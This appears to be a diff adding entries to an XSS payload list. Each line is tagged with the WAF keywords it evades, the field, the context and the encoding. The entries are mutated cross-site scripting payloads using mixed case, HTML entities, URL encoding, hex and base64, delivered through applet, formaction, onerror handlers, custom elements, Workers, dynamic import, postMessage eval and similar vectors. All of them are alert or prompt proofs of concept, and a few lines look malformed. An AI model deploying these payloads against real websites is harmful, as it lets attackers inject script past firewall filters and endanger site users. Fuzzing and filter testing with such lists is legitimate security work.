+[WAF:script,alert|FIELD:applet|CONTEXT:html|ENCODING:html]&gt;&lt;applet code="javascript:alert(1)"&gt;
+[WAF:script,alert|FIELD:applet|CONTEXT:html|ENCODING:html]&&#x67;t;&lt;applet code="JAvasCRIPt:aLe&#x72;t(1)"&gt;
+[WAF:script,alert|FIELD:applet|CONTEXT:html|ENCODING:html]&gt;&&#x6c;t;applet code="&#x6a;avasc&#x72;ipt:alert(1)"&gt;
+[WAF:script,alert|FIELD:applet|CONTEXT:html|ENCODING:html]&gt;&lt;A&#112;pLEt code=&quot;jAVAsCRipT:alerT(1)"&gT;
+[WAF:script,alert|FIELD:applet|CONTEXT:html|ENCODING:html]&g&#116;;&lt;appl&#101;t code=&quot;javascript:alert(1)"&gt;
+[WAF:script,onerror|FIELD:form|CONTEXT:html|ENCODING:multipart]>--boundary\r\nContent-Disposition: form-data; name="x"\r\n\r\n<form action="javascript:alert(1)"><input type="submit">
+[WAF:script,onerror|FIELD:form|CONTEXT:html|ENCODING:multipart]>--bouNdAry\R\NCoNtent-DiSPOsItion: form-daTA; nAMe="x"\r\n\R\n<fOrm AcTion="JaVAscrIpT:AlErt(1)"><InPut tYpe="subMiT">
+[WAF:script,onerror|FIELD:form|CONTEXT:html|ENCODING:multipart]>--boundary\r\nContent-Disposition: form-data; name="x"\r\n\r\n<form action="jAvAScript:aLErT(1)"><input type="submit">
+[WAF:alert,onerror|FIELD:input|CONTEXT:html|ENCODING:url]%3E%3Cinput%20type%3D%22image%22%20src%3D%22x%22%20formaction%3D%22javascript:prompt(1)%22%3E
+[WAF:alert,onerror|FIELD:input|CONTEXT:html|ENCODING:url]%3E%3ciNPuT%20typE%3D%22IMaGe%22%20Src%3D%22x%22%20form%61%63Tion%3D%22jaV%61ScrIp%74:promPt(1)%22%3e
+[WAF:alert,onerror|FIELD:input|CONTEXT:html|ENCODING:url]%3E%3Cinput%20type%3D%22image%22%20src%3D%22x%22%20formaction%3D%22jAvAsCrIpT:prompt(1)%22%3E
+[WAF:alert,onerror|FIELD:input|CONTEXT:html|ENCODING:url]%3E%3Cinput%20type%3D%22image%22%20src%3D%22x%22%20formaction%3D%22%6Aav%61script:prompt(1)%22%3E
+[WAF:script|FIELD:button|CONTEXT:html|ENCODING:html]&gt;&lt;button formaction="javascript:alert(1)"&gt;click&lt;/button&gt;
+[WAF:script|FIELD:button|CONTEXT:html|ENCODING:html]&gt;&&#x6c;t;b&#x75;tt&#x6f;n formaction="javascript:alert(1)"&gt;click&lt;/button&gt;
+[WAF:script|FIELD:button|CONTEXT:html|ENCODING:html]&gt;&lt;BuTtoN formaCtiOn="javAscrI&#112;T:alert(1)"&gt;cLIcK&lt;/&#98;UttoN&gt;
+[WAF:script|FIELD:button|CONTEXT:html|ENCODING:html]&gt&#59;&lt;butto&#110; forma&#99;tion="javascript:alert(1)"&gt;click&lt;/button&gt;
+[WAF:script|FIELD:button|CONTEXT:html|ENCODING:html]&gt;&lt;button formaction="JAvascrIpt:aLErT(1)"&gt;clic&#x6b;&lt;/button&gt;
+[WAF:onerror|FIELD:video|CONTEXT:html|ENCODING:url]%3E%3Cvideo%20src%3D%22x%22%20onerror%3D%22alert(1)%22%3E
+[WAF:onerror|FIELD:video|CONTEXT:html|ENCODING:url]%3E%3Cvideo%20src%3D%22%78%22%20oner%72or%3D%22aler%74(1)%22%3E
+[WAF:onerror|FIELD:video|CONTEXT:html|ENCODING:url]%3E%3%63VidEo%20Src%3%44%22x%22%20onErrOr%3%44%22aLert(1)%22%3E
+[WAF:|FIELD:audio|CONTEXT:html|ENCODING:base64]><audio src="data:audio/wav;base64,AAA=" onerror="alert(1)">
+[WAF:|FIELD:audio|CONTEXT:html|ENCODING:base64]><aUDIo sRC="daTa:Audio/wav;bAsE64,AAa=" ONErrOr="Alert(1)">
+[WAF:|FIELD:audio|CONTEXT:html|ENCODING:base64]><audio src="data:audio/wav;base64,AAA=" ONerRor="aLErT(1)">
+[WAF:script,alert|FIELD:portal|CONTEXT:html|ENCODING:url]%3E%3Cportal%20src%3D%22data%3Atext/html,%3Cscript%3Ealert(1)%3C/script%3E%22%3E
+[WAF:script,alert|FIELD:portal|CONTEXT:html|ENCODING:url]%3e%3cportal%20%73Rc%3d%22datA%3ATExt/H%54ml,%3cSCript%3%45alErt(1)%3c/scripT%3E%22%3E
+[WAF:script,alert|FIELD:portal|CONTEXT:html|ENCODING:url]%3E%3Cportal%20%73rc%3D%22data%3Atext/html,%3Cscript%3Ealer%74(1)%3C/script%3E%22%3%45
+[WAF:script,onerror|FIELD:template|CONTEXT:html|ENCODING:html]&gt;&lt;template&gt;&lt;script&gt;alert(1)&lt;/script&gt;&lt;/template&gt;
+[WAF:script,onerror|FIELD:template|CONTEXT:html|ENCODING:html]&Gt;&lt;tEMplaTe&&#103;t;&LT;scRipT&Gt;ALeRt(1)&lT;/SCrIpt&GT;&lT;/teMplate&Gt;
+[WAF:script,onerror|FIELD:template|CONTEXT:html|ENCODING:html]&gt;&&#x6c;t;template&gt;&lt;&#x73;CriPT&gt;AlERt(1)&lt;/sCriPT&gt;&lt;/template&gt;
+[WAF:script,onerror|FIELD:template|CONTEXT:html|ENCODING:html]&gt;&lt;tem&#112;late&gt;&lt;s&#99;ript&gt;alert(1)&lt;/script&gt;&lt;/template&gt;
+[WAF:script,onerror|FIELD:template|CONTEXT:html|ENCODING:html]&gt;&lt;tem&#x70;late&gt;&lt;script&gt;alert(1)&lt;/script&gt;&lt;/template&gt;
+[WAF:alert,onerror|FIELD:slot|CONTEXT:html|ENCODING:shadow>><slot name="x"><script>prompt(1)</script></slot>
+[WAF:script|FIELD:custom|CONTEXT:js|ENCODING:hex]'; customElements.define('\x78\x2d\x78', class extends HTMLElement { connectedCallback() { \x61\x6c\x65\x72\x74(1) } }); //
+[WAF:script|FIELD:custom|CONTEXT:js|ENCODING:hex]'; \x63ustomEl\x65ments.define('\x78\x2d\x78', class extends HTMLElement { connectedCallback() { \x61\x6c\x65\x72\x74(1) } }); //
+[WAF:script|FIELD:custom|CONTEXT:js|ENCODING:hex]'; customEl\x65ments.define('\x78\x2d\x78', class extends HTMLElement { connectedCallback() { \x61\x6c\x65\x72\x74(1) } }); //
+[WAF:onerror|FIELD:worker|CONTEXT:js|ENCODING:base64]'; new Worker('data:text/javascript;base64,YWxlcnQoMSk='); //
+[WAF:onerror|FIELD:worker|CONTEXT:js|ENCODING:base64]'; new Worker('data:text/jAVaScRiPT;base64,YWxlcnQoMSk='); //
+[WAF:onerror|FIELD:worker|CONTEXT:js|ENCODING:base64]'; neW WorkER('daTa:text/javAsCripT;bAse64,yWxlcnQOmSk='); //
+[WAF:|FIELD:blob|CONTEXT:js|ENCODING:hex]'; new Blob(['\x3c\x73\x63\x72\x69\x70\x74\x3e\x61\x6c\x65\x72\x74(1)\x3c\x2f\x73\x63\x72\x69\x70\x74\x3e'], {type: 'text/html'}); //
+[WAF:|FIELD:blob|CONTEXT:js|ENCODING:hex]'; new Blob(['\\x783c\x73\x63\x72\x69\x70\x74\x3e\x61\x6c\x65\x72\x74(1)\x3c\x2f\x73\x63\x72\x69\x70\x74\x3e'], {type: 'text/html'}); //
+[WAF:|FIELD:blob|CONTEXT:js|ENCODING:hex]'; new Blob(['\x3c\x73\x63\x72\x69\x70\x74\x3e\x61\x6c\x65\x72\x74(1)\x3c\x2f\x73\x63\x72\x69\x70\x74\x3e'], {\x74ype: 'text/html'}); //
+[WAF:script,alert|FIELD:import|CONTEXT:js|ENCODING:url]'; import('data%3Atext/javascript,alert(1)'); //
+[WAF:script,alert|FIELD:import|CONTEXT:js|ENCODING:url]'; im%70oR%74('datA%3AtexT/JA%76asCript,alErT(1)'); //
+[WAF:script,alert|FIELD:import|CONTEXT:js|ENCODING:url]'; im%70or%74('data%3Atext/javascript,alert(1)'); //
+[WAF:script,onerror|FIELD:websocket|CONTEXT:url|ENCODING:url]ws%3A%2F%2Fexample.com%2F%22%3E%3Cscript%3Ealert(1)%3C%2Fscript%3E
+[WAF:script,onerror|FIELD:websocket|CONTEXT:url|ENCODING:url]w%53%3A%2F%2FexamPLE.coM%2f%22%3e%3CscRiPt%3%45a%4C%65rt(1)%3c%2Fscript%3e
+[WAF:script,onerror|FIELD:websocket|CONTEXT:url|ENCODING:url]ws%3A%2F%2Fexample.com%2F%22%3E%3C%73cript%3Eale%72t(1)%3C%2%46script%3E
+[WAF:alert,onerror|FIELD:postmessage|CONTEXT:js|ENCODING:base64]'; window.addEventListener('message', function(e){eval(atob(e.data))}); postMessage(btoa('alert(1)'), '*'); //
+[WAF:alert,onerror|FIELD:postmessage|CONTEXT:js|ENCODING:base64]'; windoW.aDdeVeNtLisTener('MessAgE', functioN(e){eval(Atob(e.daTA))}); posTMesSaGe(btoa('alErt(1)'), '*'); //
+[WAF:alert,onerror|FIELD:postmessage|CONTEXT:js|ENCODING:base64]'; WInDow.addEventListener('message', fUnctIoN(e){EVAl(atob(e.data))}); postMessage(btoa('aleRt(1)'), '*'); //
+[WAF:script|FIELD:storage|CONTEXT:js|ENCODING:html]'; localStorage.setItem('x', '&lt;img src=x onerror=alert(1)&gt;'); //
+[WAF:script|FIELD:storage|CONTEXT:js|ENCODING:html]'; LoCaL&#115;TORAge.sETItem('x', '&LT;Img Src=x OnERRor=alErt(1&#41;&GT;'); //
+[WAF:script|FIELD:storage|CONTEXT:js|ENCODING:html]'; loc&#x61;lStorage.setItem('x', '&lt;img src=x ONerrOr=aLert(1)&gt;'); //
+[WAF:script|FIELD:storage|CONTEXT:js|ENCODING:html]'; loc&#x61;lStorage.setItem('x', '&lt;img src=x onerror=alert(1)&gt;'); //
+[WAF:script|FIELD:storage|CONTEXT:js|ENCODING:html]'; localStorage.setItem('&#120;', '&lt;img src=x onerror=alert(1)&gt;'); //
+[WAF:onerror|FIELD:clipboard|CONTEXT:js|ENCODING:url]'; navigator.clipboard.writeText('%3Cscript%3Ealert(1)%3C/script%3E'); //
+[WAF:onerror|FIELD:clipboard|CONTEXT:js|ENCODING:url]'; Navigator.clipBoaRd.wRiTEtEXt('%3CSC%52iP%74%3Ealert(1)%3C/sCrIPt%3E'); //
+[WAF:onerror|FIELD:clipboard|CONTEXT:js|ENCODING:url]'; navigator.clipboard.%77riteTex%74('%3Cscri%70t%3Ealer%74(1)%3C/script%3E'); //
+[WAF:|FIELD:notify|CONTEXT:js|ENCODING:hex]'; Notification.requestPermission(function(){\x61\x6c\x65\x72\x74(1)}); //
+[WAF:|FIELD:notify|CONTEXT:js|ENCODING:hex]'; Notification.req\x75estPermission(function(){\x61\x6c\x65\x72\x74(1)}); //
+[WAF:|FIELD:notify|CONTEXT:js|ENCODING:hex]'; \x4eotification.\x72equestPermission(FuNctioN(){\x61\x6c\x65\x72\x74(1)}); //
